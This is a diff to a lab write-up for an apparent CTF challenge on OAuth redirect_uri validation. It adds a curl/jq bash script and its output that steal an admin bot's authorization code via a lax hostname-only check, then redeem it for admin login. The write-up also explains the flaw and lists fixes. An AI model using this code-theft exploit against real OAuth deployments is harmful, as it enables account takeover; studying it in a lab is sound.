@@ -124,12 +124,12 @@ done(find_flag(r.text))
 $ python3 solves/s37_oauth.py
 [*] Probe redirect_uri validation with OUR OWN provider account (player)
     http://evil.example/cb           -> 400 redirect_uri not allowed
-    http://localhost:5000/other      -> 302 http://localhost:5000/other?code=48FCsyZ_isrN6L0a&state=
-    http://localhost:5001/collect    -> 302 http://localhost:5001/collect?code=yQxpMQTIZuo1YbRb&state=
+    http://localhost:5000/other      -> 302 http://localhost:5000/other?code=P6ookhMET3nRkTuu&state=
+    http://localhost:5001/collect    -> 302 http://localhost:5001/collect?code=q6hsfNo8QOVvMJfi&state=
 [*] Hostname 'localhost' is all that's checked: port and path are free -> our server is allowed
     malicious link: http://localhost:5000/oauth/provider/authorize?client_id=shop&redirect_uri=http%3A%2F%2Flocalhost%3A5001%2Fcollect&state=x
     bot: {'bot': 'visited'}
-    leaked: {'args': {'code': 'k0lTWrMptPoDB30_', 'state': 'x'}, 'body': '', 'path': '/collect?code=k0lTWrMptPoDB30_&state=x'}
+    leaked: {'args': {'code': '-ZsovHqStKKOtoyl', 'state': 'x'}, 'body': '', 'path': '/collect?code=-ZsovHqStKKOtoyl&state=x'}
 [*] Redeem the stolen code at the legitimate client callback
     callback: logged in to client as admin
     me: {'billing_token': 'FLAG{redirect_uri_host_check_only}', 'user': 'admin'}
@@ -140,6 +140,50 @@ $ python3 solves/s37_oauth.py
 **Interpretation:** Probing with our own account: a foreign host is rejected (400), but `localhost:5000/other` and `localhost:5001/collect` (a different **port and path** on the same hostname) both get a code, so validation is hostname-only. We sent the admin bot an authorize link with `redirect_uri=http://localhost:5001/collect`; the provider (seeing the admin's session) redirected the bot there with the admin's code. Redeeming that code at the real client callback logged us in **as admin**, and `/oauth/client/me` returned the billing token.
 
 **Why it works:** The provider treated "same host" as "same client". In real deployments, the equivalent is any attacker-influenced URL on the allowed domain: user pages, an open redirect, a different port or app on the same host. Fixes: exact-match `redirect_uri` against the registered list, require PKCE, check `state`, and bind codes to client and redirect URI at the token exchange.
+
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s37 -->
+_File: `challenges/web/scripts/lab/solves/s37_oauth.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 37 OAuth redirect_uri from a Kali terminal: test redirect_uri values with curl (no redirects followed),
+# send the victim a link that redirects their code to us, redeem it at the real callback.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000; A=http://localhost:5001; AUTH=$T/oauth/provider/authorize
+curl -s -X POST $A/reset >/dev/null
+for uri in http://evil.example/cb http://localhost:5000/other $A/collect; do
+  printf '%-30s -> %s\n' "$uri" "$(curl -s -o /dev/null -w '%{http_code} %{redirect_url}' -b provider_user=player -G $AUTH --data-urlencode client_id=shop --data-urlencode "redirect_uri=$uri")"
+done
+link="$AUTH?client_id=shop&redirect_uri=$(jq -rn --arg u "$A/collect" '$u|@uri')&state=x"
+curl -s -G $T/bot/visit --data-urlencode demo=37 --data-urlencode "url=$link" | jq -c .
+sleep 1; code=$(curl -s $A/log | jq -r '.[] | .args.code // empty' | head -1); echo "[*] leaked code: $code"
+J=/tmp/wk/w37.jar; rm -f $J
+curl -s -c $J -b $J -G $T/oauth/client/callback --data-urlencode "code=$code" | head -c 120; echo
+curl -s -b $J $T/oauth/client/me | tee /tmp/wk/w37; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w37 | head -1)"
+```
+<!-- END demo-kali s37 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s37 -->
+```text
+$ bash solves/s37_oauth.sh
+http://evil.example/cb         -> 400 
+http://localhost:5000/other    -> 302 http://localhost:5000/other?code=Fl1-aSnKNke3aqac&state=
+http://localhost:5001/collect  -> 302 http://localhost:5001/collect?code=l-J3DqVqCHry8De3&state=
+{"bot":"visited"}
+[*] leaked code: VzXpAmJQov5Aidv9
+logged in to client as admin
+{"billing_token":"FLAG{redirect_uri_host_check_only}","user":"admin"}
+
+[+] FLAG: FLAG{redirect_uri_host_check_only}
+```
+<!-- END demo-kali-output s37 -->
 
 ## Troubleshooting and advanced approaches
 
